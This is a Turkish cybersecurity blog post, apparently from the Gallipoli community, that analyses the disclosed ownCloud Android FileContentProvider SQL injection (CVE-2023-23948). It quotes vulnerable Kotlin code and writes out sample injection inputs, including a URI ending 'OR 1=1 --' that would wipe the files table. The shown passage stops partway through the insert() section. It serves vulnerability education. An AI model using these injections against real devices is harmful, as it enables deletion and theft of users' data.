@@ -1,0 +1,652 @@
+<!doctype html>
+<html lang="tr">
+
+<head>
+  <meta charset="UTF-8" />
+  <link rel="icon" type="image/x-icon" href="/favicon.ico" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection | Gallipoli</title>
+  <meta name="description" content="Bu yazıda, ownCloud uygulamasında keşfedilen bir zafiyetin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği ve istismar yöntemlerini kapsamaktadır.">
+  <meta name="robots" content="max-image-preview:large">
+  <meta name="author" content="Simge Yiğit">
+  <meta property="og:site_name" content="Gallipoli">
+  <meta property="og:locale" content="tr_TR">
+  <meta property="og:title" content="Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection | Gallipoli">
+  <meta property="og:description" content="Bu yazıda, ownCloud uygulamasında keşfedilen bir zafiyetin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği ve istismar yöntemlerini kapsamaktadır.">
+  <meta property="og:image" content="https://gallipoli.xyz/blogs/img/sql-rapor-analiz/owncloudlogo.png">
+  <meta property="og:image:alt" content="Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://gallipoli.xyz/blog/analiz-sql/">
+  <meta property="article:published_time" content="2026-04-05T17:20:14Z">
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:site" content="@Gallipolixyz">
+  <meta name="twitter:title" content="Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection | Gallipoli">
+  <meta name="twitter:description" content="Bu yazıda, ownCloud uygulamasında keşfedilen bir zafiyetin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği ve istismar yöntemlerini kapsamaktadır.">
+  <meta name="twitter:image" content="https://gallipoli.xyz/blogs/img/sql-rapor-analiz/owncloudlogo.png">
+  <meta name="twitter:image:alt" content="Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection">
+  <link rel="alternate" type="application/rss+xml" title="Gallipoli Cybersecurity Blog" href="/feed.xml">
+  <link rel="canonical" href="https://gallipoli.xyz/blog/analiz-sql/">
+  <script id="page-structured-data" type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"Organization","@id":"https://gallipoli.xyz/#organization","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"description":[{"@value":"Gallipoli (gallipoli.xyz) is a volunteer cybersecurity community that publishes Turkish and English articles, hosts online events, and offers learning tracks and career support.","@language":"en"},{"@value":"Gallipoli (gallipoli.xyz), Türkçe ve İngilizce yazılar yayımlayan, çevrim içi etkinlikler düzenleyen, eğitim alanları ve kariyer desteği sunan gönüllü bir siber güvenlik topluluğudur.","@language":"tr"}],"slogan":"A hacker saved my life","email":"contact@gallipoli.xyz","url":"https://gallipoli.xyz/","logo":"https://gallipoli.xyz/assets/GallipoliLogo.png","sameAs":["https://www.linkedin.com/company/gallipolixyz/","https://www.youtube.com/@gallipolixyz","https://www.instagram.com/gallipolixyz/","https://x.com/Gallipolixyz","https://t.me/gallipolixyz","https://github.com/gallipolixyz","https://kick.com/gallipolixyz"]},{"@type":"WebSite","@id":"https://gallipoli.xyz/#website","name":"Gallipoli","alternateName":["Gallipolixyz","gallipoli.xyz"],"url":"https://gallipoli.xyz/","publisher":{"@id":"https://gallipoli.xyz/#organization"},"inLanguage":["en","tr"]},{"@type":"WebPage","@id":"https://gallipoli.xyz/blog/analiz-sql/#webpage","name":"Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection","description":"Bu yazıda, ownCloud uygulamasında keşfedilen bir zafiyetin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği ve istismar yöntemlerini kapsamaktadır.","url":"https://gallipoli.xyz/blog/analiz-sql/","inLanguage":"tr","isPartOf":{"@id":"https://gallipoli.xyz/#website"},"mainEntity":{"@id":"https://gallipoli.xyz/blog/analiz-sql/#article"},"breadcrumb":{"@id":"https://gallipoli.xyz/blog/analiz-sql/#breadcrumb"}},{"@type":"BreadcrumbList","@id":"https://gallipoli.xyz/blog/analiz-sql/#breadcrumb","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://gallipoli.xyz/"},{"@type":"ListItem","position":2,"name":"Blog","item":"https://gallipoli.xyz/blog/"},{"@type":"ListItem","position":3,"name":"Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection","item":"https://gallipoli.xyz/blog/analiz-sql/"}]},{"@type":"BlogPosting","@id":"https://gallipoli.xyz/blog/analiz-sql/#article","url":"https://gallipoli.xyz/blog/analiz-sql/","headline":"Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection","description":"Bu yazıda, ownCloud uygulamasında keşfedilen bir zafiyetin detaylı analizini ve raporunu inceleyeceğiz. Raporun içeriği, zafiyetin nasıl keşfedildiği ve istismar yöntemlerini kapsamaktadır.","inLanguage":"tr","image":"https://gallipoli.xyz/blogs/img/sql-rapor-analiz/owncloudlogo.png","keywords":["bug-bounty","android","sql-injection"],"datePublished":"2026-04-05T17:20:14Z","author":{"@type":"Person","name":"Simge Yiğit"},"publisher":{"@id":"https://gallipoli.xyz/#organization"},"mainEntityOfPage":{"@id":"https://gallipoli.xyz/blog/analiz-sql/#webpage"}}]}</script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-QWGSJB3DHZ"></script>
+  <script>
+    window.dataLayer = window.dataLayer || [];
+    function gtag() { dataLayer.push(arguments); }
+    gtag('js', new Date());
+
+    gtag('config', 'G-QWGSJB3DHZ', { send_page_view: false });
+  </script>
+  <script type="module" crossorigin src="/assets/index-DRYgEn3J.js"></script>
+  <link rel="modulepreload" crossorigin href="/assets/animations-BvHTwIYM.js">
+  <link rel="modulepreload" crossorigin href="/assets/vendor-CJi6exXm.js">
+  <link rel="modulepreload" crossorigin href="/assets/icons-DwQ1p4Bw.js">
+  <link rel="stylesheet" crossorigin href="/assets/index-CpLkmWVE.css">
+</head>
+
+<body>
+  <div id="root"><div class="min-h-screen bg-black text-white"><nav aria-label="Main navigation" lang="en" class="mx-auto flex max-w-5xl flex-wrap gap-4 px-5 pt-5"><a class="underline" href="/">Home</a><a class="underline" href="/about/">About</a><a class="underline" href="/programs/">Programs</a><a class="underline" href="/events/">Events</a><a class="underline" href="/blog/">Blog</a><a class="underline" href="/teams/">Team</a><a class="underline" href="/contact/">Contact</a></nav><main id="main-content" class="mx-auto w-full max-w-5xl px-5 py-10"><nav aria-label="Breadcrumb" class="mb-5"><ol><li><a class="underline" href="/">Home</a></li><li><a class="underline" href="/blog/">Blog</a></li><li aria-current="page">Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection</li></ol></nav><article class="prose prose-invert max-w-none break-words"><header><h1 id="bug-bounty-rapor-analizi--owncloud-android--filecontentprovider-sql-injection">Bug Bounty Rapor Analizi : ownCloud Android — FileContentProvider SQL Injection</h1><p>Simge Yiğit · <time datetime="2026-04-05T17:20:14Z">5 Nisan 2026</time></p></header><p><img src="/blogs/img/sql-rapor-analiz/owncloudlogo.png" alt="" loading="lazy" decoding="async"/></p>
+<hr/>
+<p>Bu yazıda, ownCloud Android uygulamasında keşfedilen ve CVE-2023–23948 olarak kayıtlara geçen SQL Injection zafiyetini, orijinal HackerOne raporunu temel alarak inceleyeceğiz. Zafiyet, uygulamanın veri yönetimi için kullandığı FileContentProvider bileşeninin exported=true olarak bırakılmasından kaynaklanıyor. Cihazdaki herhangi bir uygulama — hiçbir özel izin istemeden — bu bileşen üzerinden SQL Injection gerçekleştirebiliyor.</p>
+<p>Rapor, GitHub Security Lab (GHSL) ekibinden Tony Torralba (@atorralba) tarafından hazırlanmış. GHSL, açık kaynak projelerde güvenlik araştırmaları yapan ve responsible disclosure süreçlerini yöneten bir ekip. Orijinal rapora HackerOne #1650264 üzerinden ulaşabilirsiniz.</p>
+<h2 id="hedef-uygulama-owncloud-android">Hedef Uygulama: ownCloud Android</h2>
+<p>ownCloud, açık kaynaklı bir self-hosted dosya senkronizasyon ve paylaşım platformu. Temelde Dropbox veya Google Drive gibi servislerin, kullanıcının kendi sunucusunda barındırabildiği bir alternatifi olarak tanımlanabilir.</p>
+<p>Uygulamanın Android tarafı, kullanıcıların sunucudaki dosyalarına mobil cihaz üzerinden erişmesini sağlıyor. Uygulama içerisinde veri yönetimi ve dosya bilgilerinin tutulması gibi işlemler için Android&#x27;in ContentProvider mekanizması aktif olarak kullanılıyor. Zafiyetin odak noktası da tam olarak bu bileşenin veriyi nasıl işlediği.</p>
+<h2 id="android-sandbox-ve-exported-bileşenler">Android Sandbox ve Exported Bileşenler</h2>
+<p>Android&#x27;de her uygulama bir sandbox içinde çalışır — bir uygulama, diğerinin verilerine, dosyalarına veya bileşenlerine doğrudan erişemez. Bu, Android&#x27;in temel güvenlik modelidir. Ancak bazı durumlarda uygulamalar birbirleriyle iletişim kurmak zorundadır: bir planlayıcı uygulamasının Google Takvim&#x27;deki etkinliklere erişmesi, bir dosya yöneticisinin bulut depolama uygulamasının verilerini listelemesi gibi.</p>
+<p>Bir Android bileşeni (Activity, Service, BroadcastReceiver veya ContentProvider) AndroidManifest.xml dosyasında android:exported=&quot;true&quot; olarak işaretlendiğinde, cihazdaki diğer uygulamalar bu bileşene erişebilir hale gelir. Bu kasıtlı bir tasarım kararıdır, uygulamalar arası iletişimi mümkün kılar. Ama güvenlik açısından kritik bir anlam taşır: exported=true demek, o bileşenin attack surface&#x27;e (saldırı yüzeyine) dahil olması demektir. Eğer exported bileşende yeterli güvenlik kontrolleri yoksa — permission tanımlı değilse, gelen veriler doğrulanmıyorsa — cihazdaki herhangi bir uygulama bu bileşeni kötüye kullanabilir.</p>
+<h2 id="contentprovider-nedir">ContentProvider Nedir?</h2>
+<p>Android&#x27;de her uygulamanın kendi özel veritabanı vardır. Normalde hiçbir uygulama başka bir uygulamanın veritabanına erişemez. Ama bazen uygulamalar arasında veri paylaşmak gerekir — örneğin bir rehber uygulamasının kişi bilgilerini WhatsApp ile paylaşması gibi. İşte ContentProvider tam olarak bunu yapan Android bileşenidir.</p>
+<p>ContentProvider&#x27;ı database ile dış dünya arasında bir abstraction layer olarak düşünebilirsiniz. Veritabanına doğrudan erişimi engelleyerek, verilerin kontrollü bir şekilde taşınmasını sağlayan standart bir interface sunar. Dört temel CRUD operasyonunu destekler:</p>
+<ul>
+<li><strong>Create</strong> → insert() — Veritabanına yeni kayıt ekler</li>
+<li><strong>Read</strong> → query() — Veritabanından veri okur</li>
+<li><strong>Update</strong> → update() — Mevcut bir kaydı günceller</li>
+<li><strong>Delete</strong> → delete() — Kayıt siler</li>
+</ul>
+<p>Bu 4 metod, yazının geri kalanında sürekli karşınıza çıkacak.</p>
+<h2 id="sql-injection-neden-burada-mümkün">SQL Injection Neden Burada Mümkün?</h2>
+<p>SQL Injection, dışarıdan gelen verinin SQL komutunun yapısını değiştirebildiği durumlarda ortaya çıkar. ContentProvider bağlamında bu, dışarıdan gelen URI segmentleri, where koşulları veya ContentValues gibi parametrelerin yeterince doğrulanmadan SQL sorgularına yapıştırılması anlamına geliyor. Saldırı uzaktan (internetten) yapılmıyor — saldırganın kurbanın telefonuna zararlı bir uygulama yükletmesi gerekiyor. Ama bu uygulama hiçbir özel Android permission&#x27;ı istemiyor bile.</p>
+<h2 id="bölüm-1-kaynak-kod-i̇ncelemesi--filecontentproviderkt">Bölüm 1: Kaynak Kod İncelemesi — FileContentProvider.kt</h2>
+<p>Şimdi 1526 satırlık FileContentProvider.kt dosyasını bir code review yapıyormuş gibi baştan sona inceleyeceğiz. Her bölümde önce kodun ne yaptığını anlayacağız,sonra güvenlik açısından değerlendireceğiz.</p>
+<h3 id="11-sınıf-tanımı-ve-temel-yapı-satır-7983">1.1 Sınıf Tanımı ve Temel Yapı (Satır 79–83)</h3>
+<pre><code class="language-kotlin">class FileContentProvider(val executors: Executors = Executors()) : ContentProvider() {
+    private lateinit var dbHelper: DataBaseHelper
+    private lateinit var uriMatcher: UriMatcher
+</code></pre>
+<p>FileContentProvider sınıfı, Android&#x27;in ContentProvider() sınıfını miras alıyor. Bu demek oluyor ki Android sistemi bu sınıfı bir veritabanı kapısı olarak tanıyacak. İki önemli değişken var:</p>
+<ul>
+<li><strong>dbHelper</strong>: DataBaseHelper tipinde. SQLite veritabanına erişim sağlayan yardımcı sınıf. lateinit demek &quot;şimdilik boş, sonra dolduracağım&quot; anlamına geliyor — onCreate() metodunda initialize edilecek.</li>
+<li><strong>uriMatcher</strong>: Gelen URI&#x27;yi analiz edip hangi tablo üzerinde işlem yapılacağını belirleyen mekanizma. Mesela content://authority/file/5 adresinin &quot;tek bir dosya&quot; anlamına geldiğini bu matcher anlıyor.</li>
+</ul>
+<h3 id="12-manifest-konfigürasyonu--başlangıç-noktası">1.2 Manifest Konfigürasyonu — Başlangıç Noktası</h3>
+<p>Kaynak koda bakmadan önce, bu bileşenin AndroidManifest.xml&#x27;de nasıl tanımlandığına bakalım:</p>
+<pre><code class="language-xml">&lt;provider
+    android:name=&quot;.providers.FileContentProvider&quot;
+    android:authorities=&quot;@string/authority&quot;
+    android:enabled=&quot;true&quot;
+    android:exported=&quot;true&quot;
+    android:label=&quot;@string/sync_string_files&quot;
+    android:syncable=&quot;true&quot; /&gt;
+</code></pre>
+<p>Orijinal rapor bu satırı AndroidManifest.xml:153 olarak referans veriyor ve şöyle diyor: &quot;The FileContentProvider provider is exported... All tables in this content provider can be freely interacted with by other apps in the same device.&quot;</p>
+<p>İki kritik sorun var: exported=&quot;true&quot; ve hiçbir permission tanımı yok. Bu demek oluyor ki cihazdaki herhangi bir uygulama — zararlı olsun veya olmasın — FileContentProvider&#x27;ın tüm CRUD metodlarına sınırsız erişim elde ediyor. Saldırının ilk koşulu daha Manifest&#x27;te sağlanmış durumda.</p>
+<h3 id="13-uri-routing-oncreate-satır-280301">1.3 URI Routing: onCreate() (Satır 280–301)</h3>
+<pre><code class="language-kotlin">override fun onCreate(): Boolean {
+    dbHelper = DataBaseHelper(context)
+    val authority = context?.resources?.getString(R.string.authority)
+    uriMatcher = UriMatcher(UriMatcher.NO_MATCH)
+    uriMatcher.addURI(authority, null, ROOT_DIRECTORY)        // 3
+    uriMatcher.addURI(authority, &quot;file/&quot;, SINGLE_FILE)        // 1
+    uriMatcher.addURI(authority, &quot;file/#&quot;, SINGLE_FILE)       // 1
+    uriMatcher.addURI(authority, &quot;dir/&quot;, DIRECTORY)           // 2
+    uriMatcher.addURI(authority, &quot;dir/#&quot;, DIRECTORY)          // 2
+    uriMatcher.addURI(authority, &quot;shares/&quot;, SHARES)           // 4
+    uriMatcher.addURI(authority, &quot;shares/#&quot;, SHARES)          // 4
+    uriMatcher.addURI(authority, &quot;capabilities/&quot;, CAPABILITIES) // 5
+    uriMatcher.addURI(authority, &quot;capabilities/#&quot;, CAPABILITIES) // 5
+    uriMatcher.addURI(authority, &quot;uploads/&quot;, UPLOADS)         // 6
+    uriMatcher.addURI(authority, &quot;uploads/#&quot;, UPLOADS)        // 6
+    uriMatcher.addURI(authority, &quot;cameraUploadsSync/&quot;, CAMERA_UPLOADS_SYNC) // 7
+    uriMatcher.addURI(authority, &quot;cameraUploadsSync/#&quot;, CAMERA_UPLOADS_SYNC) // 7
+    uriMatcher.addURI(authority, &quot;quotas/&quot;, QUOTAS)           // 8
+    uriMatcher.addURI(authority, &quot;quotas/#&quot;, QUOTAS)          // 8
+    return true
+}
+</code></pre>
+<p>Companion object&#x27;te (Satır 1354–1365) bu sabitlerin tanımlarını görüyoruz:</p>
+<pre><code class="language-kotlin">private const val SINGLE_FILE = 1
+private const val DIRECTORY = 2
+private const val ROOT_DIRECTORY = 3
+private const val SHARES = 4
+private const val CAPABILITIES = 5
+private const val UPLOADS = 6
+private const val CAMERA_UPLOADS_SYNC = 7
+private const val QUOTAS = 8
+</code></pre>
+<p>Her URI pattern&#x27;i bir tamsayı sabitiyle eşleştiriliyor. &quot;file/&quot; ve &quot;file/#&quot; iki ayrı pattern olarak kayıtlı. Buradaki # işareti &quot;burada bir sayı olacak&quot; demek.</p>
+<p>Ama çok kritik bir güvenlik noktası var: # sadece UriMatcher&#x27;ın eşleştirme kuralıdır — gelen değerin gerçekten sayı olduğunu doğrulamaz. file/5 de file/1 OR 1=1 de aynı SINGLE_FILE olarak eşleşir. UriMatcher bir input validation mekanizması değildir. Bu sadece routing içindir. Bu detay, ileride göreceğimiz URI injection zafiyetlerinin temel nedeni.</p>
+<h3 id="14-veritabanı-yapısı-tablo-tanımları-satır-10471194">1.4 Veritabanı Yapısı: Tablo Tanımları (Satır 1047–1194)</h3>
+<p>Code review&#x27;da veritabanı şemasını anlamak kritik. createFilesTable() (Satır 1047) ile başlayalım:</p>
+<pre><code class="language-kotlin">private fun createFilesTable(db: SQLiteDatabase) {
+    db.execSQL(
+        &quot;CREATE TABLE &quot; + ProviderTableMeta.FILE_TABLE_NAME + &quot;(&quot; +
+            ProviderTableMeta._ID + &quot; INTEGER PRIMARY KEY, &quot; +
+            ProviderTableMeta.FILE_NAME + &quot; TEXT, &quot; +
+            ProviderTableMeta.FILE_PATH + &quot; TEXT, &quot; +
+            ProviderTableMeta.FILE_PARENT + &quot; INTEGER, &quot; +
+            ProviderTableMeta.FILE_CREATION + &quot; INTEGER, &quot; +
+            // ... diğer kolonlar ...
+            ProviderTableMeta.FILE_PRIVATE_LINK + &quot; TEXT );&quot;
+    )
+}
+</code></pre>
+<p>Dikkat çekici şey: _ID hariç hiçbir kolonda NOT NULL kısıtlaması yok. FILE_NAME, FILE_PATH, FILE_ACCOUNT_OWNER gibi kritik alanlar NULL olabiliyor — veri bütünlüğü açısından zayıf bir tasarım. Ayrıca capabilities, uploads, camera_uploads_sync, user_quotas, user_avatars ve ocshares tabloları da benzer şekilde tanımlanmış.</p>
+<p>Bu tablolar PoC exploit&#x27;lerinde doğrudan hedef alınacak — özellikle files tablosunun path kolonu, çalınan veriyi taşımak için kullanılacak.</p>
+<h3 id="15-projection-mapler-satır-13671523">1.5 Projection Map&#x27;ler (Satır 1367–1523)</h3>
+<pre><code class="language-kotlin">private val fileProjectionMap = HashMap&lt;String, String&gt;()
+init {
+    fileProjectionMap[ProviderTableMeta._ID] = ProviderTableMeta._ID
+    fileProjectionMap[ProviderTableMeta.FILE_PARENT] = ProviderTableMeta.FILE_PARENT
+    fileProjectionMap[ProviderTableMeta.FILE_NAME] = ProviderTableMeta.FILE_NAME
+    // ... her izin verilen kolon tek tek listeleniyor ...
+}
+</code></pre>
+<p>Dosyada fileProjectionMap, shareProjectionMap, capabilityProjectionMap, uploadProjectionMap, cameraUploadSyncProjectionMap ve quotaProjectionMap olmak üzere 6 ayrı projection map tanımlı. Her biri, ilgili tablo için izin verilen kolon isimlerinin whitelist&#x27;i.</p>
+<p>query() metodunda sqlQuery.isStrict = true ile birlikte kullanıldığında, saldırganın projection parametresi üzerinden SQL injection yapması engelleniyor. Orijinal rapor da bunu teyit ediyor: &quot;note that projection is safe because of the use of a projection map&quot;</p>
+<p>Bu, dosyadaki tek düzgün çalışan savunma mekanizması. Ama maalesef sadece projection parametresini koruyor — WHERE koşulundaki, URI segment&#x27;lerdeki ve ContentValues key&#x27;lerindeki injection&#x27;ları engellemez şekilde bırakılmış.</p>
+<h3 id="16-yetersiz-güvenlik-kontrolü--tekrar-eden-pattern">1.6 Yetersiz Güvenlik Kontrolü — Tekrar Eden Pattern</h3>
+<p>Her CRUD metodunun private versiyonunun başında aynı kontrol tekrarlanıyor. Bunu ilk olarak delete() metodunda görelim (Satır 102–105):</p>
+<pre><code class="language-kotlin">private fun delete(db: SQLiteDatabase, uri: Uri, where: String?, whereArgs: Array&lt;String&gt;?): Int {
+    if (where != null &amp;&amp; whereArgs == null) {
+        throw IllegalArgumentException(&quot;Selection not allowed, use parameterized queries&quot;)
+    }
+</code></pre>
+<p>Aynı kontrol query() (Satır 311–313) ve update() (Satır 465–467) metodlarında da var. Geliştirici burada iyi niyetli bir güvenlik kontrolü denemiş: &quot;Eğer where koşulu varsa ama whereArgs yoksa, izin verme&quot; diyor. Bu iki açıdan yetersiz:</p>
+<ol>
+<li><strong>URI&#x27;yi kapsamıyor</strong>: Asıl zafiyet uri.pathSegments[1] üzerinden geliyor ve bu kontrol URI&#x27;yi hiç kontrol etmiyor. URI&#x27;den gelen değer bu kontrolü tamamen bypass ediyor.</li>
+<li><strong>Kolayca bypass ediliyor</strong>: Saldırgan whereArgs olarak boş olmayan bir array gönderip (new String[]{&quot;a&quot;}) where parametresine istediği SQL kodunu enjekte edebilir. Kontrol yalnızca where != null VE whereArgs == null durumunu yakalıyor.</li>
+</ol>
+<p>Bu, false sense of security olarak bilinen duruma bir örnektir — kısmi bir kontrol, geliştiriciye &quot;burası güvende&quot; yanılgısı verir.</p>
+<h2 id="bölüm-2-crud-metodlarındaki-zafiyetler">Bölüm 2: CRUD Metodlarındaki Zafiyetler</h2>
+<p>Kaynak kodu incelediğimize göre, şimdi orijinal raporun tespit ettiği her injection noktasını kaynak kodla eşleştirelim. Rapor, ContentProvider&#x27;ın 4 CRUD metodunun her birini ayrı ayrı analiz etmiş.</p>
+<h3 id="21-delete-metodu--7-injection-noktası">2.1 delete() Metodu — 7 Injection Noktası</h3>
+<p>Orijinal rapor şöyle başlıyor: &quot;User input enters the content provider through the three parameters of this method: uri, where, whereArgs&quot;</p>
+<p>Yani delete() metodunun 3 parametresinin hepsi potansiyel saldırı girdisi. Public delete() metodu (Satır 85–100) transaction yönetimi yapıp gerçek işi private versiyona devrediyor:</p>
+<pre><code class="language-kotlin">override fun delete(uri: Uri, where: String?, whereArgs: Array&lt;String&gt;?): Int {
+    val count: Int
+    val db = dbHelper.writableDatabase
+    db.beginTransaction()
+    try {
+        count = delete(db, uri, where, whereArgs)
+        db.setTransactionSuccessful()
+    } finally {
+        db.endTransaction()
+    }
+    context?.contentResolver?.notifyChange(uri, null)
+    return count
+}
+</code></pre>
+<p>dbHelper.writableDatabase ile yazılabilir veritabanı bağlantısı alınıyor — hem okuma hem silme/ekleme/güncelleme yapılabilir demek. Transaction &quot;ya hep ya hiç&quot; mantığında çalışır: içindeki tüm işlemler başarılıysa commit edilir (setTransactionSuccessful), değilse hepsi geri alınır. finally bloğu, hata olsa bile transaction&#x27;ı kapatmayı garanti eder. notifyChange ile &quot;veritabanı değişti&quot; sinyali gönderiliyor ki veriyi dinleyen UI bileşenleri ekranı güncelleyebilsin.</p>
+<p>Şimdi zafiyetlerin yaşandığı private delete() metoduna (Satır 102–173) bakalım:</p>
+<h4 id="injection-12-single_file-ve-directory--uri-path-segment-injection">Injection 1–2: SINGLE_FILE ve DIRECTORY — URI Path Segment Injection</h4>
+<pre><code class="language-kotlin">SINGLE_FILE -&gt; {
+    val c = query(uri, null, where, whereArgs, null)
+    var remoteId: String? = &quot;&quot;
+    if (c.moveToFirst()) {
+        remoteId = c.getStringFromColumnOrThrow(ProviderTableMeta.FILE_REMOTE_ID)
+        c.close()
+    }
+    Timber.d(&quot;Removing FILE $remoteId&quot;)
+    count = db.delete(
+        ProviderTableMeta.FILE_TABLE_NAME,
+        ProviderTableMeta._ID + &quot;=&quot; + uri.pathSegments[1] +     // ← ZAFİYET #1
+            if (!TextUtils.isEmpty(where))
+                &quot; AND ($where)&quot;                                   // ← ZAFİYET #2
+            else &quot;&quot;, whereArgs
+    )
+}
+</code></pre>
+<p>Satır 121&#x27;e dikkat: uri.pathSegments[1] değeri doğrudan SQL string&#x27;ine string concatenation (+) ile ekleniyor. Hiçbir sanitization, validation veya parameterized query yok.</p>
+<p>Normalde bir ContentProvider&#x27;a content://com.owncloud.android/file/5 gibi bir URI gönderilir. Burada 5 kısmı uri.pathSegments[1] ile alınır ve bir sayı olmalıdır. Ama hatırlayın: UriMatcher&#x27;ın # pattern&#x27;i bunu doğrulamıyor. Saldırgan buraya SQL kodu gönderebilir.</p>
+<p>Bir saldırgan şu URI&#x27;yi gönderdiğinde:</p>
+<pre><code>content://com.owncloud.android/file/1 OR 1=1 --
+</code></pre>
+<p>Oluşan SQL:</p>
+<pre><code class="language-sql">DELETE FROM files WHERE _id = 1 OR 1=1 --
+</code></pre>
+<p>1=1 her zaman doğru olduğundan tablodaki TÜM dosya kayıtları silinir. -- ise SQL&#x27;de yorum işareti — sonraki her şeyi devre dışı bırakır.</p>
+<p>İkinci injection noktası where parametresi: &quot; AND ($where)&quot; kısmı da dışarıdan geliyor. Parantez içine alınmış olması onu güvenli yapmıyor. Saldırgan where parametresine &quot;1=1) OR (1=1&quot; gibi bir değer gönderirse, parantezleri kırıp SQL yapısını değiştirebilir.</p>
+<p>Aynı pattern DIRECTORY bloğunda (Satır 152–160) da birebir tekrarlanıyor:</p>
+<pre><code class="language-kotlin">DIRECTORY -&gt; {
+    // ... recursive silme ...
+    count += db.delete(
+        ProviderTableMeta.FILE_TABLE_NAME,
+        ProviderTableMeta._ID + &quot;=&quot; + uri.pathSegments[1] +  // ← AYNI ZAFİYET
+            if (!TextUtils.isEmpty(where))
+                &quot; AND ($where)&quot;
+            else &quot;&quot;, whereArgs
+    )
+}
+</code></pre>
+<h4 id="injection-37-where-parametresi-ile-doğrudan-injection">Injection 3–7: where Parametresi ile Doğrudan Injection</h4>
+<pre><code class="language-kotlin">ROOT_DIRECTORY -&gt;
+    count = db.delete(ProviderTableMeta.FILE_TABLE_NAME, where, whereArgs)
+CAPABILITIES -&gt;
+    count = db.delete(ProviderTableMeta.CAPABILITIES_TABLE_NAME, where, whereArgs)
+UPLOADS -&gt;
+    count = db.delete(ProviderTableMeta.UPLOADS_TABLE_NAME, where, whereArgs)
+CAMERA_UPLOADS_SYNC -&gt;
+    count = db.delete(ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, where, whereArgs)
+QUOTAS -&gt;
+    count = db.delete(ProviderTableMeta.USER_QUOTAS_TABLE_NAME, where, whereArgs)
+</code></pre>
+<p>Orijinal rapor bu 5 satırın her birini // injection olarak işaretlemiş. İlk bakışta &quot;where ve whereArgs birlikte gidiyor, bu parameterized query değil mi?&quot; diye düşünebilirsiniz. Ama dikkat: where parametresinin içeriği dışarıdan geliyor! Android ContentProvider API&#x27;sinde where parametresi bir SQL WHERE cümlesidir. Normalde geliştiriciler ? yer tutucuları kullanmalı, ama ContentProvider&#x27;ın doğası gereği where string&#x27;i dışarıdan gelen uygulamadan alınır. Eğer ContentProvider exported ise, saldırgan bu string&#x27;e istediğini yazabilir.</p>
+<p>Satır 103&#x27;teki kontrol (where != null &amp;&amp; whereArgs == null) sadece whereArgs&#x27;ın null olma durumunu kontrol ediyor. Saldırgan whereArgs olarak boş olmayan bir array gönderip where parametresine SQL kodu enjekte edebilir.</p>
+<p>Dikkat edilmesi gereken bir ayrıntı: SHARES bloğunda db.delete() yerine Room DAO kullanılıyor:</p>
+<pre><code class="language-kotlin">SHARES -&gt; count =
+    OwncloudDatabase.getDatabase(MainApp.appContext).shareDao().deleteShare(uri.pathSegments[1])
+</code></pre>
+<p>Room, Android&#x27;in modern ORM kütüphanesi ve sorguları derleme zamanında kontrol eder — bu yüzden SHARES&#x27;in delete işlemi güvenli. Ama bu tutarlılık diğer tablolara taşınmamış.</p>
+<h3 id="22-insert-metodu--contentvalues-key-injection">2.2 insert() Metodu — ContentValues Key Injection</h3>
+<p>Orijinal rapor şöyle diyor: &quot;The values parameter reaches the following dangerous arguments without sanitization.&quot;</p>
+<p>Public insert() metodu (Satır 183–195) yine transaction wrapper&#x27;ı ile çalışıyor ve gerçek işi private versiyona devrediyor. Private insert() metodu (Satır 197–278):</p>
+<pre><code class="language-kotlin">private fun insert(db: SQLiteDatabase, uri: Uri, values: ContentValues?): Uri {
+    when (uriMatcher.match(uri)) {
+        ROOT_DIRECTORY, SINGLE_FILE -&gt; {
+            val remotePath = values?.getAsString(ProviderTableMeta.FILE_PATH)
+            val accountName = values?.getAsString(ProviderTableMeta.FILE_ACCOUNT_OWNER)
+            val projection = arrayOf(ProviderTableMeta._ID, ProviderTableMeta.FILE_PATH,
+                ProviderTableMeta.FILE_ACCOUNT_OWNER)
+            val where = &quot;${ProviderTableMeta.FILE_PATH}=? AND ${ProviderTableMeta.FILE_ACCOUNT_OWNER}=?&quot;
+            val whereArgs = arrayOf&lt;String&gt;()
+            // ...
+            val doubleCheck = query(uri, projection, where, whereArgs, null)
+            return if (!doubleCheck.moveToFirst()) {
+                doubleCheck.close()
+                val fileId = db.insert(ProviderTableMeta.FILE_TABLE_NAME, null, values)  // injection
+                // ...
+            }
+        }
+        CAPABILITIES -&gt; {
+            val capabilityId = db.insert(ProviderTableMeta.CAPABILITIES_TABLE_NAME, null, values)  // injection
+            // ...
+        }
+        UPLOADS -&gt; {
+            val uploadId = db.insert(ProviderTableMeta.UPLOADS_TABLE_NAME, null, values)  // injection
+            // ...
+        }
+        CAMERA_UPLOADS_SYNC -&gt; {
+            val cameraUploadId = db.insert(
+                ProviderTableMeta.CAMERA_UPLOADS_SYNC_TABLE_NAME, null, values  // injection
+            )
+            // ...
+        }
+        QUOTAS -&gt; {
+            val quotaId = db.insert(
+                ProviderTableMeta.USER_QUOTAS_TABLE_NAME, null, values  // injection
+            )
+            // ...
+        }
+    }
+}
+</code></pre>
